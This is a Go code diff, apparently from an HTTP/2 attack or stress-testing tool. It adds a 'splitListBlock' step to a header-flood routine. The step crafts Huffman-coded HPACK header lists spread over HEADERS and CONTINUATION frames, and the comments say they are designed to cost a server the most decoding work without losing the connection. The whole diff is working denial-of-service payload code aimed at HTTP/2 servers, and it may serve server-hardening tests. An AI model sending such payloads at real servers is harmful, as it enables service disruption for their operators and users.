@@ -284,11 +284,34 @@ func malformedBlock() []byte {
 	return block.Bytes()
 }
 
-// largeListFlood takes turns between a list just under the limit and one over
-// it, which cost a server far more to decode than their bytes suggest.
+// largeListFlood takes turns between a list just under the limit, one over it,
+// and one over it in several frames. Each costs a server far more to decode than
+// its bytes suggest.
 func largeListFlood(a *attack, facts map[string]any) floodStep {
 	address := a.run.attacked().address
-	return headerFlood(facts, largeListBlock(address), repeatBomb(maxFrameSize)(address, kindUnary))
+	return headerFlood(facts, largeListBlock(address), repeatBomb(maxFrameSize)(address, kindUnary), splitListBlock(address))
+}
+
+// splitListBlock costs a server the most to decode that we know of without
+// losing the connection. One Huffman-coded value nearly fills the limit, and a
+// second, in HEADERS and 4 CONTINUATION, passes it at the start of the last
+// fragment. One-byte fields, which only that fragment may still hold, fill it.
+func splitListBlock(address string) []byte {
+	const size, listLimit = 5 * maxFrameSize, 65_536
+	block := append(requestBlock(address, kindUnary, 0), 0x40, 1, 'a', 0)
+	block = appendHuffman(block, 'b', listLimit-500)
+	// 'a' has 5 bits, so 8 of them take 5 bytes.
+	block = appendHuffman(block, 'c', (4*maxFrameSize+20-len(block))*8/5)
+	return append(block, bytes.Repeat([]byte{0x80 | 62}, size-len(block))...)
+}
+
+// appendHuffman adds a field, not indexed, whose value is count times "a". The
+// encoder uses Huffman coding when that is shorter.
+func appendHuffman(block []byte, name byte, count int) []byte {
+	buffer := bytes.NewBuffer(block)
+	field := hpack.HeaderField{Name: string(name), Value: strings.Repeat("a", count), Sensitive: true}
+	_ = hpack.NewEncoder(buffer).WriteField(field)
+	return buffer.Bytes()
 }
 
 // largeListBlock is a valid request that adds one short entry to the dynamic
